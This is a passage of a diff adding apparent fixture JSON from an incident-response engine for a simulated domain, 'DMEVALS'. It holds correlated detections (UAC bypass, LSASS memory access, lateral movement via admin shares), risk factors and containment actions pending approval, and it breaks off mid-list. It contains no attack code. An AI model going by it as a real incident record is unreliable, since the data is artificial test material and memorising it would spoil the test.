+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "script_block by DMEVALS\\dschrute on UTICA",
+                "event_id": "024fc75f-b196-54ee-a980-563a5cf25ee5"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "f1232897-b9cb-550a-8243-3f237f8ef3d0"
+              }
+            ]
+          },
+          {
+            "ref": "0413c6da-be13-4edd-ae97-694b9c5e0aa8",
+            "rule_id": "R2_EXEC_THEN_EVASION",
+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "script_block by DMEVALS\\dschrute on UTICA",
+                "event_id": "c27dd7c8-683a-5e6e-aa1b-fc8d5aa828c2"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "f1232897-b9cb-550a-8243-3f237f8ef3d0"
+              }
+            ]
+          },
+          {
+            "ref": "71c2784f-c6b3-4fc4-8645-0281fe5cd4bb",
+            "rule_id": "R2_EXEC_THEN_EVASION",
+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "script_block by DMEVALS\\dschrute on UTICA",
+                "event_id": "61041b41-bc57-5224-bacc-23be19df2c9d"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "f1232897-b9cb-550a-8243-3f237f8ef3d0"
+              }
+            ]
+          },
+          {
+            "ref": "11462578-c670-40a8-8bc7-311e776c37e7",
+            "rule_id": "R2_EXEC_THEN_EVASION",
+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "script_block by DMEVALS\\dschrute on UTICA",
+                "event_id": "6f1a6966-fc45-52f5-befd-fa6983473348"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "f1232897-b9cb-550a-8243-3f237f8ef3d0"
+              }
+            ]
+          },
+          {
+            "ref": "e6d6c1fd-957e-44d5-81ee-70542a2eb1b9",
+            "rule_id": "R2_EXEC_THEN_EVASION",
+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "script_block by DMEVALS\\dschrute on UTICA",
+                "event_id": "18d2538f-0ae2-5b14-a638-f83c11a80066"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "f1232897-b9cb-550a-8243-3f237f8ef3d0"
+              }
+            ]
+          },
+          {
+            "ref": "36a2a657-e93c-4a0a-b2ab-8426de91859a",
+            "rule_id": "R2_EXEC_THEN_EVASION",
+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "script_block by DMEVALS\\dschrute on UTICA",
+                "event_id": "114616d0-158d-5a93-a06a-302df5b010fa"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "f1232897-b9cb-550a-8243-3f237f8ef3d0"
+              }
+            ]
+          },
+          {
+            "ref": "a7046ad1-a4a1-4a43-b16b-109b1e32fad7",
+            "rule_id": "R6_MULTI_TACTIC_HOST",
+            "explanation": [
+              {
+                "step": "Several attack tactics on one host",
+                "summary": "execution",
+                "event_id": "59adcedb-3b25-5d7f-bacb-625541f68e06"
+              },
+              {
+                "step": "Several attack tactics on one host",
+                "summary": "persistence",
+                "event_id": "8264c9d1-a7a8-5f3b-ad9f-56c055ecfc06"
+              },
+              {
+                "step": "Several attack tactics on one host",
+                "summary": "defense-evasion",
+                "event_id": "f1232897-b9cb-550a-8243-3f237f8ef3d0"
+              }
+            ]
+          },
+          {
+            "ref": "0bc01f60-9d64-4b3f-8d9d-57f60fca4595",
+            "rule_id": "R7_HIGH_SEVERITY_SINGLE",
+            "explanation": [
+              {
+                "step": "detection",
+                "summary": "LSASS Memory on UTICA by DMEVALS\\dschrute",
+                "event_id": "0b1e9e9a-b5e7-50e2-be2e-eb6cd412e8d5"
+              }
+            ]
+          },
+          {
+            "ref": "47e06f97-9809-49d4-b5ca-868abe3439df",
+            "rule_id": "R2_EXEC_THEN_EVASION",
+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "powershell.exe by DMEVALS\\dschrute on UTICA",
+                "event_id": "334a7a2b-d5eb-50c3-89e8-59646f098e52"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "b4e1b85d-82fb-5c77-ad5f-f369f059aa3a"
+              }
+            ]
+          },
+          {
+            "ref": "beb32d3d-dde9-4b8e-98e2-40aa510b8256",
+            "rule_id": "R2_EXEC_THEN_EVASION",
+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "script_block by DMEVALS\\dschrute on UTICA",
+                "event_id": "7c8d540d-13fd-5909-8cb1-c42d6866f283"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "b4e1b85d-82fb-5c77-ad5f-f369f059aa3a"
+              }
+            ]
+          },
+          {
+            "ref": "c367330b-7652-4eec-a2a1-1ca8826bac63",
+            "rule_id": "R2_EXEC_THEN_EVASION",
+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "script_block by DMEVALS\\dschrute on UTICA",
+                "event_id": "b479d1b5-1653-563c-a253-54481718bd5c"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "b4e1b85d-82fb-5c77-ad5f-f369f059aa3a"
+              }
+            ]
+          },
+          {
+            "ref": "e2f99a11-5e83-462d-9a7b-e7f1c6fba090",
+            "rule_id": "R2_EXEC_THEN_EVASION",
+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "script_block by DMEVALS\\dschrute on UTICA",
+                "event_id": "d5baeb0a-924a-5e2e-a82e-2d73ff16a5b6"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "b4e1b85d-82fb-5c77-ad5f-f369f059aa3a"
+              }
+            ]
+          },
+          {
+            "ref": "c310edd4-842b-408c-a00c-a25d688acd40",
+            "rule_id": "R2_EXEC_THEN_EVASION",
+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "powershell.exe by DMEVALS\\dschrute on UTICA",
+                "event_id": "ddf0ee6f-27d3-5e05-b71e-2f4fbe0dd36f"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "6e7c2362-369d-5437-8cc5-f8d90e16010b"
+              }
+            ]
+          },
+          {
+            "ref": "aaa6361c-b041-41b9-a26c-94f5018931f9",
+            "rule_id": "R2_EXEC_THEN_EVASION",
+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "script_block by DMEVALS\\dschrute on UTICA",
+                "event_id": "6b9b70ef-35eb-597d-ac69-4c1eb87ed50a"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "6e7c2362-369d-5437-8cc5-f8d90e16010b"
+              }
+            ]
+          },
+          {
+            "ref": "dbe37759-35dd-463b-bcc0-fc2c8230bd10",
+            "rule_id": "R2_EXEC_THEN_EVASION",
+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "script_block by DMEVALS\\dschrute on UTICA",
+                "event_id": "8c7df9fd-fcce-5587-9d02-4df953053bc4"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "6e7c2362-369d-5437-8cc5-f8d90e16010b"
+              }
+            ]
+          },
+          {
+            "ref": "665c724f-ee68-4634-9fa5-1edcd6c80913",
+            "rule_id": "R2_EXEC_THEN_EVASION",
+            "explanation": [
+              {
+                "step": "suspicious execution",
+                "summary": "script_block by DMEVALS\\dschrute on UTICA",
+                "event_id": "e6b51574-e629-58b3-bb48-00f132ba7a9b"
+              },
+              {
+                "step": "escalation or evasion",
+                "summary": "Bypass User Account Control on UTICA",
+                "event_id": "6e7c2362-369d-5437-8cc5-f8d90e16010b"
+              }
+            ]
+          },
+          {
+            "ref": "d45f505b-6b50-4f98-b704-77502de82c42",
+            "rule_id": "R7_HIGH_SEVERITY_SINGLE",
+            "explanation": [
+              {
+                "step": "detection",
+                "summary": "LSASS Memory on UTICA by DMEVALS\\dschrute",
+                "event_id": "de8d2eb5-b05c-55de-9fc0-759c0dbe111d"
+              }
+            ]
+          },
+          {
+            "ref": "d952cd1f-26da-403a-a3e7-86c1988015ff",
+            "rule_id": "R7_HIGH_SEVERITY_SINGLE",
+            "explanation": [
+              {
+                "step": "detection",
+                "summary": "LSASS Memory on UTICA by DMEVALS\\dschrute",
+                "event_id": "a25c485c-694f-55b5-85ae-7eef6d45e551"
+              }
+            ]
+          },
+          {
+            "ref": "9c92f04b-3449-4dbb-9254-8fb86c4f424a",
+            "rule_id": "R6_MULTI_TACTIC_HOST",
+            "explanation": [
+              {
+                "step": "Several attack tactics on one host",
+                "summary": "lateral-movement",
+                "event_id": "c9f0a890-e846-5bf1-b1a7-38a5a7a32be3"
+              },
+              {
+                "step": "Several attack tactics on one host",
+                "summary": "execution",
+                "event_id": "3c27239d-1351-540f-a88d-78d3436b39f8"
+              },
+              {
+                "step": "Several attack tactics on one host",
+                "summary": "credential-access",
+                "event_id": "ad039d3c-f6c7-54d6-8c0c-8cdb43e784b4"
+              }
+            ]
+          },
+          {
+            "ref": "fea563fa-5f2a-492f-bdbd-ef77bdc8f85b",
+            "rule_id": "R7_HIGH_SEVERITY_SINGLE",
+            "explanation": [
+              {
+                "step": "detection",
+                "summary": "LSASS Memory on NEWYORK by DMEVALS\\mscott",
+                "event_id": "ad039d3c-f6c7-54d6-8c0c-8cdb43e784b4"
+              }
+            ]
+          },
+          {
+            "ref": "c5b1f000-47b2-48b4-a980-fe210c2e68fb",
+            "rule_id": "R7_HIGH_SEVERITY_SINGLE",
+            "explanation": [
+              {
+                "step": "detection",
+                "summary": "LSASS Memory on UTICA by DMEVALS\\dschrute",
+                "event_id": "10b9f550-6e1b-5d91-96c5-f75779b26851"
+              }
+            ]
+          },
+          {
+            "ref": "c19d89ab-e768-40a0-a612-457de54595d4",
+            "rule_id": "R7_HIGH_SEVERITY_SINGLE",
+            "explanation": [
+              {
+                "step": "detection",
+                "summary": "LSASS Memory on NEWYORK by DMEVALS\\mscott",
+                "event_id": "125e8edc-c5f4-563b-ae4f-3b2dfe6726a5"
+              }
+            ]
+          },
+          {
+            "ref": "96915b59-565e-4e07-b600-8060c28d3fa3",
+            "rule_id": "R3_LATERAL_ADMIN_SHARE_SERVICE",
+            "explanation": [
+              {
+                "step": "remote execution attempted",
+                "summary": "DMEVALS\\dschrute on UTICA used credentials of mscott for NEWYORK",
+                "event_id": "4a98ade8-acb3-55f8-b976-6febf53acf8b"
+              },
+              {
+                "step": "remote service or share on target",
+                "summary": "SMB/Windows Admin Shares on NEWYORK from fe80::51fc:b535:cd07:fc48",
+                "event_id": "740e60cf-dbee-5a99-be8c-06d97b54107e"
+              }
+            ]
+          },
+          {
+            "ref": "b45911f1-06d0-4f32-9b22-56fe78691455",
+            "rule_id": "R3_LATERAL_ADMIN_SHARE_SERVICE",
+            "explanation": [
+              {
+                "step": "remote execution attempted",
+                "summary": "DMEVALS\\dschrute on UTICA used credentials of mscott for NEWYORK",
+                "event_id": "27a756a2-b0e5-504e-9b9e-dfd9b9c76aba"
+              },
+              {
+                "step": "remote service or share on target",
+                "summary": "SMB/Windows Admin Shares on NEWYORK from fe80::51fc:b535:cd07:fc48",
+                "event_id": "740e60cf-dbee-5a99-be8c-06d97b54107e"
+              }
+            ]
+          }
+        ],
+        "risk_factors": [
+          {
+            "name": "severity",
+            "contribution": 20,
+            "reason": "incident severity is critical"
+          },
+          {
+            "name": "stage",
+            "contribution": 17,
+            "reason": "furthest attack stage reached: lateral-movement"
+          },
+          {
+            "name": "asset_criticality",
+            "contribution": 15,
+            "reason": "most critical asset involved is critical"
+          },
+          {
+            "name": "privileged_identity",
+            "contribution": 0,
+            "reason": "no privileged account involved"
+          },
+          {
+            "name": "blast_radius",
+            "contribution": 3,
+            "reason": "from what the attacker holds, 2 more asset(s) and 0 crown jewel(s) are reachable"
+          },
+          {
+            "name": "path_to_crown_jewel",
+            "contribution": 10,
+            "reason": "a crown jewel is already involved in the incident"
+          },
+          {
+            "name": "exploitable_vulnerability",
+            "contribution": 5,
+            "reason": "1 remotely exploitable critical vulnerability(ies) on involved assets"
+          },
+          {
+            "name": "spread",
+            "contribution": 1.7,
+            "reason": "2 host(s) involved"
+          },
+          {
+            "name": "confidence",
+            "contribution": 0,
+            "reason": "score scaled by confidence 0.90"
+          },
+          {
+            "name": "recency",
+            "contribution": 0,
+            "reason": "no new activity for 49672 h"
+          }
+        ],
+        "actions": [
+          {
+            "action_type": "collect_triage",
+            "target_id": "7aa88965-d9c4-5502-b140-c0ee42274c89",
+            "status": "succeeded"
+          },
+          {
+            "action_type": "kill_process",
+            "target_id": "UTICA:1380",
+            "status": "awaiting_approval"
+          },
+          {
+            "action_type": "kill_process",
+            "target_id": "UTICA:{8320f18b-27de-5ead-7d05-000000000400}",
+            "status": "awaiting_approval"
+          },
+          {
+            "action_type": "kill_process",
+            "target_id": "UTICA:{8320f18b-275a-5ead-7305-000000000400}",
+            "status": "awaiting_approval"
+          },
+          {
+            "action_type": "revoke_sessions",
+            "target_id": "4d19ad0e-aa96-5048-bd87-d16abe55db0b",
+            "status": "awaiting_approval"
+          },
+          {
+            "action_type": "reset_password",
+            "target_id": "4d19ad0e-aa96-5048-bd87-d16abe55db0b",
+            "status": "awaiting_approval"
+          },
+          {
+            "action_type": "isolate_host",
+            "target_id": "7aa88965-d9c4-5502-b140-c0ee42274c89",
+            "status": "awaiting_approval"
+          },
+          {
+            "action_type": "kill_process",
+            "target_id": "UTICA:6936",
+            "status": "awaiting_approval"
+          },
+          {
+            "action_type": "kill_process",
+            "target_id": "UTICA:7524",
+            "status": "awaiting_approval"
+          },
+          {
+            "action_type": "revoke_sessions",
+            "target_id": "da7513c5-059d-5a77-b432-75b0fb508450",
+            "status": "awaiting_approval"
+          },
+          {
+            "action_type": "collect_triage",
+            "target_id": "a0fc6593-81f6-5717-b502-945aa2dd9821",
+            "status": "succeeded"
+          },
+          {
+            "action_type": "reset_password",
+            "target_id": "da7513c5-059d-5a77-b432-75b0fb508450",
+            "status": "awaiting_approval"
+          },
+          {
+            "action_type": "isolate_host",
+            "target_id": "a0fc6593-81f6-5717-b502-945aa2dd9821",
+            "status": "awaiting_approval"
+          }
+        ],
+        "catalog": [
+          {
+            "action_type": "collect_triage",
+            "target_type": "asset",
+            "description": "Collect a triage package (process list, autoruns, recent logs) from the host",
+            "candidates": [
+              {
+                "id": "7aa88965-d9c4-5502-b140-c0ee42274c89",
+                "label": "UTICA",
+                "facts": {
+                  "criticality": "medium",
+                  "role": "workstation",
+                  "resolved": true
+                },
+                "evidence": [
+                  "59adcedb-3b25-5d7f-bacb-625541f68e06",
+                  "024fc75f-b196-54ee-a980-563a5cf25ee5",
+                  "0c241b97-a51d-5980-a471-432ca8f6808b",
+                  "c27dd7c8-683a-5e6e-aa1b-fc8d5aa828c2",
+                  "8264c9d1-a7a8-5f3b-ad9f-56c055ecfc06",
+                  "61041b41-bc57-5224-bacc-23be19df2c9d",
+                  "6f1a6966-fc45-52f5-befd-fa6983473348",
+                  "18d2538f-0ae2-5b14-a638-f83c11a80066",
+                  "903e2bb2-f4e6-50cd-b01f-8581a4cd927b",
+                  "114616d0-158d-5a93-a06a-302df5b010fa",
+                  "53bc732a-cdcb-5ceb-a093-85e7b4fbee66",
+                  "782e59f3-feee-5790-bb65-b51b4158c3d8",
+                  "01911556-feb3-584a-8118-58733888e243",
+                  "37d33c76-8242-5317-ab97-5f2082dfd6b8",
+                  "b4e1b85d-82fb-5c77-ad5f-f369f059aa3a",
+                  "f1232897-b9cb-550a-8243-3f237f8ef3d0",
+                  "334a7a2b-d5eb-50c3-89e8-59646f098e52",
+                  "ddf0ee6f-27d3-5e05-b71e-2f4fbe0dd36f",
+                  "6b9b70ef-35eb-597d-ac69-4c1eb87ed50a",
+                  "7c8d540d-13fd-5909-8cb1-c42d6866f283"
+                ]
+              },
+              {
+                "id": "a0fc6593-81f6-5717-b502-945aa2dd9821",
+                "label": "NEWYORK",
+                "facts": {
+                  "criticality": "critical",
+                  "role": "domain_controller",
+                  "resolved": true
+                },
+                "evidence": [
+                  "c9f0a890-e846-5bf1-b1a7-38a5a7a32be3",
+                  "3c27239d-1351-540f-a88d-78d3436b39f8",
+                  "125e8edc-c5f4-563b-ae4f-3b2dfe6726a5",
+                  "ad039d3c-f6c7-54d6-8c0c-8cdb43e784b4",
+                  "740e60cf-dbee-5a99-be8c-06d97b54107e"
+                ]
+              }
+            ]
+          },
+          {
+            "action_type": "kill_process",
+            "target_type": "process",
+            "description": "Terminate the process and its children",
+            "candidates": [
+              {
+                "id": "UTICA:{8320f18b-275a-5ead-7305-000000000400}",
+                "label": "powershell.exe (pid 6560) on UTICA",
+                "facts": {
+                  "host": "UTICA",
+                  "pid": 6560,
+                  "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                  "system_process": false
+                },
+                "evidence": [
+                  "f1232897-b9cb-550a-8243-3f237f8ef3d0",
+                  "8264c9d1-a7a8-5f3b-ad9f-56c055ecfc06",
+                  "6e7c2362-369d-5437-8cc5-f8d90e16010b"
+                ]
+              },
+              {
+                "id": "UTICA:1380",
+                "label": "cmd.exe (pid 1380) on UTICA",
+                "facts": {
+                  "host": "UTICA",
+                  "pid": 1380,
+                  "image": "C:\\Windows\\System32\\cmd.exe",
+                  "system_process": false
+                },
+                "evidence": [
+                  "01911556-feb3-584a-8118-58733888e243"
+                ]
+              },
+              {
+                "id": "UTICA:{8320f18b-27de-5ead-7d05-000000000400}",
+                "label": "cmd.exe (pid 1380) on UTICA",
+                "facts": {
+                  "host": "UTICA",
+                  "pid": 1380,
+                  "image": "C:\\Windows\\System32\\cmd.exe",
+                  "system_process": false
+                },
+                "evidence": [
+                  "37d33c76-8242-5317-ab97-5f2082dfd6b8"
+                ]
+              },
+              {
+                "id": "UTICA:7524",
+                "label": "powershell.exe (pid 7524) on UTICA",
+                "facts": {
+                  "host": "UTICA",
+                  "pid": 7524,
+                  "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                  "system_process": false
+                },
+                "evidence": [
+                  "334a7a2b-d5eb-50c3-89e8-59646f098e52",
+                  "4a98ade8-acb3-55f8-b976-6febf53acf8b",
+                  "27a756a2-b0e5-504e-9b9e-dfd9b9c76aba",
+                  "4a20931c-1586-58a7-9310-4571f1d045d5"
+                ]
+              },
+              {
+                "id": "UTICA:6936",
+                "label": "control.exe (pid 6936) on UTICA",
+                "facts": {
+                  "host": "UTICA",
+                  "pid": 6936,
+                  "image": "C:\\Windows\\System32\\control.exe",
+                  "system_process": false
+                },
+                "evidence": [
+                  "b4e1b85d-82fb-5c77-ad5f-f369f059aa3a"
+                ]
+              },
+              {
+                "id": "UTICA:{8320f18b-280e-5ead-8d05-000000000400}",
+                "label": "powershell.exe (pid 7524) on UTICA",
+                "facts": {
+                  "host": "UTICA",
+                  "pid": 7524,
+                  "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                  "system_process": false
+                },
+                "evidence": [
+                  "ddf0ee6f-27d3-5e05-b71e-2f4fbe0dd36f"
+                ]
+              },
+              {
+                "id": "UTICA:6708",
+                "label": "m.exe (pid 6708) on UTICA",
+                "facts": {
+                  "host": "UTICA",
+                  "pid": 6708,
+                  "image": "C:\\Windows\\System32\\m.exe",
+                  "system_process": false
+                },
+                "evidence": [
+                  "de8d2eb5-b05c-55de-9fc0-759c0dbe111d"
+                ]
+              },
+              {
+                "id": "UTICA:{8320f18b-284e-5ead-9205-000000000400}",
+                "label": "m.exe (pid 6708) on UTICA",
+                "facts": {
+                  "host": "UTICA",
+                  "pid": 6708,
+                  "image": "C:\\Windows\\System32\\m.exe",
+                  "system_process": false
+                },
+                "evidence": [
+                  "a25c485c-694f-55b5-85ae-7eef6d45e551"
+                ]
+              },
+              {
+                "id": "NEWYORK:{1f50f819-2989-5ead-d003-000000000300}",
+                "label": "m.exe (pid 3668) on NEWYORK",
+                "facts": {
+                  "host": "NEWYORK",
+                  "pid": 3668,
+                  "image": "C:\\Windows\\System32\\m.exe",
+                  "system_process": false
+                },
+                "evidence": [
+                  "ad039d3c-f6c7-54d6-8c0c-8cdb43e784b4"
+                ]
+              },
+              {
+                "id": "NEWYORK:3668",
+                "label": "m.exe (pid 3668) on NEWYORK",
+                "facts": {
+                  "host": "NEWYORK",
+                  "pid": 3668,
+                  "image": "C:\\Windows\\System32\\m.exe",
+                  "system_process": false
+                },
+                "evidence": [
+                  "125e8edc-c5f4-563b-ae4f-3b2dfe6726a5"
+                ]
+              },
+              {
+                "id": "UTICA:7880",
+                "label": "powershell.exe (pid 7880) on UTICA",
+                "facts": {
+                  "host": "UTICA",
+                  "pid": 7880,
+                  "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                  "system_process": false
+                },
+                "evidence": [
+                  "05a18741-60de-567f-b96a-c324d1eeffd4"
+                ]
+              },
+              {
+                "id": "UTICA:{8320f18b-284d-5ead-9005-000000000400}",
+                "label": "powershell.exe (pid 7880) on UTICA",
+                "facts": {
+                  "host": "UTICA",
+                  "pid": 7880,
+                  "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+                  "system_process": false
+                },
+                "evidence": [
+                  "542aa91a-67c1-5b5a-94d8-a6980127c23c"
+                ]
+              }
+            ]
+          },
+          {
+            "action_type": "isolate_host",
+            "target_type": "asset",
+            "description": "Network-isolate the host (EDR containment)",
+            "candidates": [
+              {
+                "id": "7aa88965-d9c4-5502-b140-c0ee42274c89",
+                "label": "UTICA",
+                "facts": {
+                  "criticality": "medium",
+                  "role": "workstation",
+                  "resolved": true
+                },
+                "evidence": [
+                  "59adcedb-3b25-5d7f-bacb-625541f68e06",
+                  "024fc75f-b196-54ee-a980-563a5cf25ee5",
+                  "0c241b97-a51d-5980-a471-432ca8f6808b",
+                  "c27dd7c8-683a-5e6e-aa1b-fc8d5aa828c2",
+                  "8264c9d1-a7a8-5f3b-ad9f-56c055ecfc06",
+                  "61041b41-bc57-5224-bacc-23be19df2c9d",
+                  "6f1a6966-fc45-52f5-befd-fa6983473348",
+                  "18d2538f-0ae2-5b14-a638-f83c11a80066",
+                  "903e2bb2-f4e6-50cd-b01f-8581a4cd927b",
+                  "114616d0-158d-5a93-a06a-302df5b010fa",
+                  "53bc732a-cdcb-5ceb-a093-85e7b4fbee66",
+                  "782e59f3-feee-5790-bb65-b51b4158c3d8",
+                  "01911556-feb3-584a-8118-58733888e243",
+                  "37d33c76-8242-5317-ab97-5f2082dfd6b8",
+                  "b4e1b85d-82fb-5c77-ad5f-f369f059aa3a",
+                  "f1232897-b9cb-550a-8243-3f237f8ef3d0",
+                  "334a7a2b-d5eb-50c3-89e8-59646f098e52",
+                  "ddf0ee6f-27d3-5e05-b71e-2f4fbe0dd36f",
+                  "6b9b70ef-35eb-597d-ac69-4c1eb87ed50a",
+                  "7c8d540d-13fd-5909-8cb1-c42d6866f283"
+                ]
+              },
+              {
+                "id": "a0fc6593-81f6-5717-b502-945aa2dd9821",
+                "label": "NEWYORK",
+                "facts": {
+                  "criticality": "critical",
+                  "role": "domain_controller",
+                  "resolved": true
+                },
+                "evidence": [
+                  "c9f0a890-e846-5bf1-b1a7-38a5a7a32be3",
+                  "3c27239d-1351-540f-a88d-78d3436b39f8",
+                  "125e8edc-c5f4-563b-ae4f-3b2dfe6726a5",
+                  "ad039d3c-f6c7-54d6-8c0c-8cdb43e784b4",
+                  "740e60cf-dbee-5a99-be8c-06d97b54107e"
+                ]
+              }
+            ]
+          },
+          {
+            "action_type": "disable_account",
+            "target_type": "identity",
+            "description": "Disable the account in the directory",
+            "candidates": [
+              {
+                "id": "4d19ad0e-aa96-5048-bd87-d16abe55db0b",
+                "label": "DMEVALS\\dschrute",
+                "facts": {
+                  "privileged": false,
+                  "kind": "user"
+                },
+                "evidence": [
+                  "59adcedb-3b25-5d7f-bacb-625541f68e06",
+                  "024fc75f-b196-54ee-a980-563a5cf25ee5",
+                  "0c241b97-a51d-5980-a471-432ca8f6808b",
+                  "c27dd7c8-683a-5e6e-aa1b-fc8d5aa828c2",
+                  "61041b41-bc57-5224-bacc-23be19df2c9d",
+                  "6f1a6966-fc45-52f5-befd-fa6983473348",
+                  "18d2538f-0ae2-5b14-a638-f83c11a80066",
+                  "903e2bb2-f4e6-50cd-b01f-8581a4cd927b",
+                  "114616d0-158d-5a93-a06a-302df5b010fa",
+                  "53bc732a-cdcb-5ceb-a093-85e7b4fbee66",
+                  "782e59f3-feee-5790-bb65-b51b4158c3d8",
+                  "b4e1b85d-82fb-5c77-ad5f-f369f059aa3a",
+                  "334a7a2b-d5eb-50c3-89e8-59646f098e52",
+                  "ddf0ee6f-27d3-5e05-b71e-2f4fbe0dd36f",
+                  "6b9b70ef-35eb-597d-ac69-4c1eb87ed50a",
+                  "7c8d540d-13fd-5909-8cb1-c42d6866f283",
+                  "8c7df9fd-fcce-5587-9d02-4df953053bc4",
+                  "b479d1b5-1653-563c-a253-54481718bd5c",
+                  "e6b51574-e629-58b3-bb48-00f132ba7a9b",
+                  "48b1b44f-b224-5669-bf8c-d09e13bc8bcf"
+                ]
+              },
+              {
+                "id": "da7513c5-059d-5a77-b432-75b0fb508450",
+                "label": "DMEVALS\\mscott",
+                "facts": {
+                  "privileged": false,
+                  "kind": "user"
+                },
+                "evidence": [
+                  "4a98ade8-acb3-55f8-b976-6febf53acf8b",
+                  "27a756a2-b0e5-504e-9b9e-dfd9b9c76aba",
+                  "3c27239d-1351-540f-a88d-78d3436b39f8",
+                  "125e8edc-c5f4-563b-ae4f-3b2dfe6726a5",
+                  "ad039d3c-f6c7-54d6-8c0c-8cdb43e784b4",
+                  "4a20931c-1586-58a7-9310-4571f1d045d5"
+                ]
+              }
+            ]
+          },
+          {
+            "action_type": "reset_password",
+            "target_type": "identity",
+            "description": "Force a password reset at next logon and invalidate the current one",
+            "candidates": [
+              {
+                "id": "4d19ad0e-aa96-5048-bd87-d16abe55db0b",
+                "label": "DMEVALS\\dschrute",
+                "facts": {
+                  "privileged": false,
+                  "kind": "user"
+                },
+                "evidence": [
+                  "59adcedb-3b25-5d7f-bacb-625541f68e06",
+                  "024fc75f-b196-54ee-a980-563a5cf25ee5",
+                  "0c241b97-a51d-5980-a471-432ca8f6808b",
+                  "c27dd7c8-683a-5e6e-aa1b-fc8d5aa828c2",
+                  "61041b41-bc57-5224-bacc-23be19df2c9d",
+                  "6f1a6966-fc45-52f5-befd-fa6983473348",
+                  "18d2538f-0ae2-5b14-a638-f83c11a80066",
+                  "903e2bb2-f4e6-50cd-b01f-8581a4cd927b",
+                  "114616d0-158d-5a93-a06a-302df5b010fa",
+                  "53bc732a-cdcb-5ceb-a093-85e7b4fbee66",
+                  "782e59f3-feee-5790-bb65-b51b4158c3d8",
+                  "b4e1b85d-82fb-5c77-ad5f-f369f059aa3a",
+                  "334a7a2b-d5eb-50c3-89e8-59646f098e52",
+                  "ddf0ee6f-27d3-5e05-b71e-2f4fbe0dd36f",
+                  "6b9b70ef-35eb-597d-ac69-4c1eb87ed50a",
+                  "7c8d540d-13fd-5909-8cb1-c42d6866f283",
+                  "8c7df9fd-fcce-5587-9d02-4df953053bc4",
+                  "b479d1b5-1653-563c-a253-54481718bd5c",
+                  "e6b51574-e629-58b3-bb48-00f132ba7a9b",
+                  "48b1b44f-b224-5669-bf8c-d09e13bc8bcf"
+                ]
+              },
+              {
+                "id": "da7513c5-059d-5a77-b432-75b0fb508450",
+                "label": "DMEVALS\\mscott",
+                "facts": {
+                  "privileged": false,
+                  "kind": "user"
+                },
+                "evidence": [
+                  "4a98ade8-acb3-55f8-b976-6febf53acf8b",
+                  "27a756a2-b0e5-504e-9b9e-dfd9b9c76aba",
+                  "3c27239d-1351-540f-a88d-78d3436b39f8",
+                  "125e8edc-c5f4-563b-ae4f-3b2dfe6726a5",
+                  "ad039d3c-f6c7-54d6-8c0c-8cdb43e784b4",
+                  "4a20931c-1586-58a7-9310-4571f1d045d5"
+                ]
+              }
+            ]
+          },
+          {
+            "action_type": "revoke_sessions",
+            "target_type": "identity",
+            "description": "Revoke the account’s sessions and Kerberos tickets",
+            "candidates": [
+              {
+                "id": "4d19ad0e-aa96-5048-bd87-d16abe55db0b",
+                "label": "DMEVALS\\dschrute",
+                "facts": {
+                  "privileged": false,
+                  "kind": "user"
+                },
+                "evidence": [
+                  "59adcedb-3b25-5d7f-bacb-625541f68e06",
+                  "024fc75f-b196-54ee-a980-563a5cf25ee5",
+                  "0c241b97-a51d-5980-a471-432ca8f6808b",
+                  "c27dd7c8-683a-5e6e-aa1b-fc8d5aa828c2",
+                  "61041b41-bc57-5224-bacc-23be19df2c9d",
+                  "6f1a6966-fc45-52f5-befd-fa6983473348",
+                  "18d2538f-0ae2-5b14-a638-f83c11a80066",
+                  "903e2bb2-f4e6-50cd-b01f-8581a4cd927b",
+                  "114616d0-158d-5a93-a06a-302df5b010fa",
+                  "53bc732a-cdcb-5ceb-a093-85e7b4fbee66",
+                  "782e59f3-feee-5790-bb65-b51b4158c3d8",
+                  "b4e1b85d-82fb-5c77-ad5f-f369f059aa3a",
+                  "334a7a2b-d5eb-50c3-89e8-59646f098e52",
+                  "ddf0ee6f-27d3-5e05-b71e-2f4fbe0dd36f",
+                  "6b9b70ef-35eb-597d-ac69-4c1eb87ed50a",
+                  "7c8d540d-13fd-5909-8cb1-c42d6866f283",
